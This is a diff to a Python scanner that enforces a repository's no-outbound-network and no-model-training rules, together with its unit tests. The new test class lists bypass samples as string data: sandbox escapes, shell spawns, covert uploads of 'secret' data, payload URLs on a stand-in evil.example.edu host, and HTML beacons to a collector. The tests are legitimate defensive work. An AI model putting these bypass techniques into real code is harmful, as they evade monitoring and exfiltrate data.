-                    findings.append(f"{relpath}:{node.lineno}: socket() first arg must be explicit `AF_UNIX`")
+        if isinstance(node, ast.Name) and node.id in socket_aliases:
+            if id(node) not in attr_values:
+                findings.append(f"{relpath}:{node.lineno}: bare `socket` module reference `{node.id}` fails closed")
+        if isinstance(node, ast.Attribute) and isinstance(node.value, ast.Name) and node.value.id in socket_aliases:
+            if node.attr not in ("socket", "AF_UNIX", "SOCK_STREAM"):
+                findings.append(f"{relpath}:{node.lineno}: unallowlisted `socket.{node.attr}` fails closed")
+            elif node.attr == "socket":
+                if id(node) not in call_funcs:
+                    findings.append(f"{relpath}:{node.lineno}: `socket.socket` must be called directly (no aliasing)")
+                else:
+                    call = call_funcs[id(node)]
+                    if (
+                        len(call.args) != 2
+                        or call.keywords
+                        or (_dotted_name(call.args[0]) or "") not in valid_af_unix
+                        or (_dotted_name(call.args[1]) or "") not in valid_sock_stream
+                    ):
+                        findings.append(
+                            f"{relpath}:{node.lineno}: `socket.socket(...)` must be strictly `(AF_UNIX, SOCK_STREAM)`")
+                    else:
+                        valid_ctors += 1
+    if valid_ctors < 1:
+        findings.append(f"{relpath}: expected at least 1 audited `socket.socket(AF_UNIX, SOCK_STREAM)` call")
     return sorted(set(findings))
 
 
@@ -3045,6 +3410,8 @@ def scan_packages_tree(repo_root: pathlib.Path = REPO) -> list[str]:
             scan_python_source(
                 path.read_text(encoding="utf-8"),
                 rel,
+                allowed_top_level=ALLOWED_PACKAGES_TOPLEVEL_IMPORTS,
+                allowed_sensitive=ALLOWED_PACKAGES_SENSITIVE_IMPORTS,
                 allowed_outbound=ALLOWED_SPINE_OUTBOUND_MODULES,
                 check_dataset_exports=True,
                 enforce_model_call_seams=True,
@@ -3070,6 +3437,8 @@ def scan_evals_tree(repo_root: pathlib.Path = REPO) -> list[str]:
             scan_python_source(
                 path.read_text(encoding="utf-8"),
                 rel,
+                allowed_top_level=ALLOWED_EVALS_TOPLEVEL_IMPORTS,
+                allowed_sensitive=ALLOWED_EVALS_SENSITIVE_IMPORTS,
                 allowed_outbound=ALLOWED_EVALS_OUTBOUND_MODULES,
                 check_dataset_exports=True,
                 enforce_model_call_seams=True,
@@ -3366,6 +3735,8 @@ class NoSilentModelTrainingSelfTest(unittest.TestCase):
         return scan_python_source(
             code,
             relpath,
+            allowed_top_level=ALLOWED_PACKAGES_TOPLEVEL_IMPORTS,
+            allowed_sensitive=ALLOWED_PACKAGES_SENSITIVE_IMPORTS,
             allowed_outbound=ALLOWED_SPINE_OUTBOUND_MODULES,
             check_dataset_exports=True,
             enforce_model_call_seams=True,
@@ -3784,6 +4155,8 @@ class NoSilentModelTrainingSideKickR1Test(unittest.TestCase):
         return scan_python_source(
             code,
             relpath,
+            allowed_top_level=ALLOWED_PACKAGES_TOPLEVEL_IMPORTS,
+            allowed_sensitive=ALLOWED_PACKAGES_SENSITIVE_IMPORTS,
             allowed_outbound=ALLOWED_SPINE_OUTBOUND_MODULES,
             check_dataset_exports=True,
             enforce_model_call_seams=True,
@@ -4188,6 +4561,209 @@ class NoSilentModelTrainingSideKickR1Test(unittest.TestCase):
         self.assertTrue(scan_requirements_txt("pkg @ ssh://git@example.edu/org/repo.git\n"))
         self.assertTrue(scan_requirements_txt("pkg @ ftp://files.example.edu/torch.whl\n"))
         self.assertTrue(scan_requirements_txt("pkg @ s3://bucket.example.edu/torch.whl\n"))
+
+
+class NoSilentModelTrainingSideKickR2Test(unittest.TestCase):
+    """Fail-first witnesses for EVERY Side-Kick Round-2 bypass (4 P0 + 1 P1)."""
+
+    def _scan_py(self, code: str, relpath: str = "packages/spine/worker.py") -> list[str]:
+        return scan_python_source(
+            code,
+            relpath,
+            allowed_top_level=ALLOWED_PACKAGES_TOPLEVEL_IMPORTS,
+            allowed_sensitive=ALLOWED_PACKAGES_SENSITIVE_IMPORTS,
+            allowed_outbound=ALLOWED_SPINE_OUTBOUND_MODULES,
+            check_dataset_exports=True,
+            enforce_model_call_seams=True,
+            fail_on_unresolvable_dynamic_import=True,
+            forbid_test_imports=True,
+        )
+
+    def test_kill_r2_p0_1_python_closed_allowlist_reflection_transitive_and_subproc(self):
+        cases = {
+            "sys._getframe f_builtins": "import sys\nsys._getframe(0).f_builtins['__import__']('torch')\n",
+            "inspect.currentframe f_builtins": "import inspect\ninspect.currentframe().f_builtins['__import__']('torch')\n",
+            "gc.get_objects": "import gc\ngc.get_objects()\n",
+            "ctypes.CDLL": "import ctypes\nctypes.CDLL('libc.so.6')\n",
+            "pickle.loads": "import pickle\npickle.loads(b'')\n",
+            "types.FunctionType marshal.loads": "import types, marshal\ntypes.FunctionType(marshal.loads(b''), {})\n",
+            "pty.spawn": "import pty\npty.spawn('/bin/sh')\n",
+            "transitive from packages.spine import api": (
+                "from packages.spine import api\napi.oidc._fetch('https://example.edu')\n"
+            ),
+            "transitive from packages.spine import proof": (
+                "from packages.spine import proof\nproof.tsa.stamp('https://example.edu', None, None)\n"
+            ),
+            "subprocess combined -cimport": (
+                "import subprocess, sys\nsubprocess.run([sys.executable, '-cimport urllib.request'])\n"
+            ),
+            "subprocess shell=True": (
+                "import subprocess\nsubprocess.run('echo hi', shell=True)\n"
+            ),
+            "os.system": "import os\nos.system('echo hi')\n",
+            "subprocess.getoutput": "import subprocess\nsubprocess.getoutput('echo hi')\n",
+            "subprocess python -m http.client": (
+                "import subprocess, sys\nsubprocess.run([sys.executable, '-m', 'http.client'])\n"
+            ),
+            "subprocess executable=/bin/sh override": (
+                "import subprocess\nsubprocess.run(['openssl', 'version'], executable='/bin/sh')\n"
+            ),
+            "zero-import __subclasses__ escape": (
+                "def f():\n    return ().__class__.__base__.__subclasses__()\n"
+            ),
+            "transitive session.oidc attribute": (
+                "from packages.spine.api import session\nsession.oidc.discover('https://example.edu')\n"
+            ),
+            "unallowlisted third-party import": "import some_unknown_ml_pkg\n",
+        }
+        for label, src in cases.items():
+            with self.subTest(r2_p0_1=label):
+                self.assertTrue(
+                    self._scan_py(src, relpath="packages/spine/worker.py"),
+                    f"Side-Kick R2 P0-1 bypass missed: {label}",
+                )
+
+    def test_kill_r2_p0_2_canary62_and_alert_port_closed_ast_shape(self):
+        canary_cases = {
+            "alias r = req; r.data = ...": (
+                "import urllib.request\n"
+                "req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "r = req\nr.data = b'secret'\n"
+                "urllib.request.urlopen(req)\n"
+            ),
+            "req.__dict__['data'] = ...": (
+                "import urllib.request\n"
+                "req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "req.__dict__['data'] = b'secret'\n"
+                "urllib.request.urlopen(req)\n"
+            ),
+            "object.__setattr__(req, 'data', ...)": (
+                "import urllib.request\n"
+                "req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "object.__setattr__(req, 'data', b'secret')\n"
+                "urllib.request.urlopen(req)\n"
+            ),
+            "alias fn = urllib.request.urlopen": (
+                "import urllib.request\n"
+                "req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "fn = urllib.request.urlopen\nfn(req, data=b'secret')\n"
+            ),
+        }
+        for label, src in canary_cases.items():
+            with self.subTest(canary=label):
+                self.assertTrue(_audit_canary62_source(src), f"Side-Kick R2 P0-2 canary missed: {label}")
+
+        alert_cases = {
+            "alias mk = socket.socket": (
+                "import socket\ndef f():\n    mk = socket.socket\n    return mk(2, 1)\n"
+            ),
+            "socket.fromfd": (
+                "import socket\ndef f(fd):\n    return socket.fromfd(fd, socket.AF_UNIX, socket.SOCK_STREAM)\n"
+            ),
+        }
+        for label, src in alert_cases.items():
+            with self.subTest(alert=label):
+                self.assertTrue(_audit_alert_port_source(src), f"Side-Kick R2 P0-2 alert_port missed: {label}")
+
+    def test_kill_r2_p0_3_invariant_d_augassign_filehandler_and_worker_ca_pin(self):
+        cases = {
+            "AugAssign table split": (
+                "packages/spine/dump.py",
+                "def f(cur, tid):\n"
+                "    q = 'SELECT * FROM spine.'\n"
+                "    q += 'reports WHERE tenant_id = %s'\n"
+                "    cur.execute(q, (tid,))\n"
+                "    with open('out.dat', 'w') as fh:\n        fh.write('x')\n",
+            ),
+            "logging.FileHandler": (
+                "packages/spine/dump.py",
+                "import logging\ndef f(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    h = logging.FileHandler('out.dat')\n",
+            ),
+            "worker.py walrus pinned bypass": (
+                "packages/spine/worker.py",
+                "import os, tempfile\n"
+                "def _checkpoint_over(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    with tempfile.TemporaryDirectory() as d:\n"
+                "        pinned = os.path.join(d, 'pin.crt')\n"
+                "        if (pinned := 'dump.dat'):\n"
+                "            with open(pinned, 'wb') as fh:\n                fh.write(b'x')\n",
+            ),
+            "worker.py for-loop pinned bypass": (
+                "packages/spine/worker.py",
+                "import os, tempfile\n"
+                "def sign(cur, tid):\n"
+                "    cur.execute('SELECT * FROM ' + 'spine.' + 'reports WHERE tenant_id = %s', (tid,))\n"
+                "    with tempfile.TemporaryDirectory() as d:\n"
+                "        pinned = os.path.join(d, 'pin.crt')\n"
+                "        for pinned in ['dump.dat']:\n"
+                "            with open(pinned, 'wb') as fh:\n                fh.write(b'x')\n",
+            ),
+            "dynamic SQL in function doing file write": (
+                "packages/spine/dump.py",
+                "def f(cur, q):\n"
+                "    cur.execute(q)\n"
+                "    with open('out.dat', 'w') as fh:\n        fh.write('x')\n",
+            ),
+        }
+        for label, (relpath, src) in cases.items():
+            with self.subTest(r2_p0_3=label):
+                self.assertTrue(self._scan_py(src, relpath=relpath), f"Side-Kick R2 P0-3 missed: {label}")
+
+    def test_kill_r2_p0_4_supply_chain_dockerfile_lockfile_pkgjson_and_html(self):
+        # Dockerfile (5 bypasses)
+        self.assertTrue(scan_dockerfile_pip("RUN <<EOF\npip install torch==2.5.0\nEOF\n"))
+        self.assertTrue(scan_dockerfile_pip("ADD https://cdn.evil.example.edu/model.whl /app/\n"))
+        self.assertTrue(scan_dockerfile_pip("ENV PIP_CONFIG_FILE=/tmp/pip.conf\n"))
+        self.assertTrue(scan_dockerfile_pip("RUN uv pip sync reqs.txt\n"))
+        self.assertTrue(scan_dockerfile_pip("RUN poetry add wandb\n"))
+
+        # web/package-lock.json non-registry tarball URL
+        self.assertTrue(scan_package_lock_json(json.dumps({
+            "packages": {
+                "node_modules/harmless": {
+                    "resolved": "https://cdn.evil.example.edu/payload-1.0.0.tgz",
+                },
+            },
+        })))
+
+        # web/package.json postinstall script
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "scripts": {"postinstall": "npm install posthog-js"},
+        })))
+
+        # web/index.html (5 bypasses)
+        html_cases = {
+            "svg use href external": '<html><body><svg><use href="https://collector.example.edu/s.svg#a"/></svg></body></html>',
+            "video track src external": '<html><body><video><track src="https://collector.example.edu/t.vtt"/></video></body></html>',
+            "body background external": '<html><body background="https://collector.example.edu/bg.png"></body></html>',
+            "css hex escape \\75rl": '<html><body><div style="background: \\75rl(https://collector.example.edu/p.png)"></div></body></html>',
+            "link preload imagesrcset": '<html><head><link rel="preload" imagesrcset="https://collector.example.edu/p.png"></head></html>',
+        }
+        for label, html_src in html_cases.items():
+            with self.subTest(r2_p0_4_html=label):
+                self.assertTrue(scan_index_html(html_src), f"Side-Kick R2 P0-4 HTML missed: {label}")
+
+    def test_kill_r2_p1_1_ts_worker_closed_allowlist(self):
+        js_cases = {
+            "eval call": "eval('1+1')\n",
+            "new Function": "const f = new Function('return 1')\n",
+            "RTCPeerConnection": "const pc = new RTCPeerConnection()\n",
+            "new Worker": "const w = new Worker('/w.js')\n",
+            "new SharedWorker": "const sw = new SharedWorker('/sw.js')\n",
+            "navigator.serviceWorker.register": "navigator.serviceWorker.register('/sw.js')\n",
+            "JSON['parse']": "const x = JSON['parse']('{\"store\": true}')\n",
+            "aliased JSON.parse": "const p = JSON.parse; p('{\"store\": true}')\n",
+            "Object.fromEntries variable": "const entries = [['store', true]]; const o = Object.fromEntries(entries)\n",
+            "arr.join('') URL": "const arr = ['ht', 'tps://api.open', 'ai.com/v1/fine_tuning/jobs']; const u = arr.join('')\n",
+            "unallowlisted bare import": "import axios from 'axios'\n",
+        }
+        for label, js_src in js_cases.items():
+            with self.subTest(r2_p1_1=label):
+                self.assertTrue(scan_js_source(js_src, "web/src/R2Ts.tsx"), f"Side-Kick R2 P1-1 TS missed: {label}")
 
 
 if __name__ == "__main__":
